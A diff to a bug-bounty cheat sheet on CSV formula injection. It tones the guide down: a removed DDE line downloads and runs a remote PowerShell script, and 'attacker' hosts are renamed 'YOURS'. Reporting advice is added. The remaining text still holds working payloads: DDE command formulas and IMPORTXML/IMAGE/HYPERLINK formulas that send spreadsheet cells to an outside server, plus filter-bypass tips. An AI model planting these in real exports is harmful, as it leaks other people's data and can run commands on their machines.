@@ -8,26 +8,24 @@ metadata:
 # CSV Injection (Formula Injection)
 
 ## Shortcut
-Put a formula in any field that gets exported (name, address, note). Start the value with `=`, `+`, `-`, `@` (or tab/CR before `=`). In Excel, DDE (`=cmd|'/C calc'!A0`) runs commands on open; in Google Sheets, `=IMPORTXML(...)` exfiltrates data to your server. Download the export and confirm the cell is a live formula.
+Put a formula in any field that gets exported (name, address, note). Start the value with `=`, `+`, `-`, `@` (or tab/CR before `=`). Find the export that someone ELSE opens: an admin's user list, orders, an audit log. Download it and look at the raw file: does the cell begin with your sign?
 
 ## Detection
 - Submit `=1+1` in an exported field; open the CSV — if the cell shows `2`, formulas execute.
-- Submit `=HYPERLINK("//attacker/?x","click")` or a Sheets `IMPORT*` and watch for a callback.
-- False positives: apps that prefix cells with `'` or escape leading `=`/`+`/`-`/`@` are protected. Verify the raw exported byte is the formula char, not quoted.
+- In the middle of a row: `foo","=1+1` opens a new cell if quotes are not doubled. Look at the raw file, not at the page.
+- `=HYPERLINK("https://YOURS/?d="&A2,"click")`: a click sends the neighbour cell. Works in Excel and Sheets, needs the click.
 
 ## Payloads
-Excel DDE / command exec (victim must allow the prompts):
+Excel DDE. Starting programs this way is off by default in supported versions since January 2022 (ADV170021), so don't promise code execution:
 ```
 =cmd|'/C calc'!A0
-=cmd|'/C powershell IEX(wget attacker/shell.ps1)'!A0
 @SUM(1+1)*cmd|'/C calc'!A0
-=rundll32|'URL.dll,OpenURL calc.exe'!A
 ```
-Google Sheets remote fetch / blind exfil:
+Google Sheets: blocked until someone who may edit clicks "Allow access":
 ```
-=IMPORTXML("http://attacker/?d="&CONCATENATE(A1:A50),"//a")
-=IMPORTDATA("http://attacker/?leak")
-=IMAGE("http://attacker/?"&A1)
+=IMPORTXML("https://YOURS/?d="&CONCATENATE(A1:A50),"//a")
+=IMPORTDATA("https://YOURS/?leak")
+=IMAGE("https://YOURS/?"&A1)
 ```
 Filter-bypass obfuscation (null/whitespace between letters, prefix math):
 ```
@@ -39,9 +37,15 @@ Filter-bypass obfuscation (null/whitespace between letters, prefix math):
 - Quote-escape only on `=`: try `+`, `-`, `@` starters.
 
 ## Escalation & Impact
-- Excel DDE -> RCE on the analyst's machine who opens the report (phishing-grade, needs their click-through).
-- Sheets/HYPERLINK -> data exfiltration of other cells (adjacent sensitive data) and credential phishing.
-- Report with a benign PoC (`=IMPORTXML` callback or `=1+1`); don't ship real malware.
+- Data of other cells goes out over a link, after a click. Code only where DDE was switched on again.
+
+## Proof
+- The raw line of the exported file with the live formula, who opens that export, and a harmless effect: `=1+1` shows 2, or the click on your link arrives with one cell of test data.
+
+## Do not report
+- Many programs refuse this class. Read their list first.
+- Your own text in your own export: without a second person who opens it there is no victim.
+- A `'` or a space in front of the sign: that is the protection.
 
 ## Tools
 - A listener (`python3 -m http.server`) / Collaborator to catch IMPORT/IMAGE callbacks.
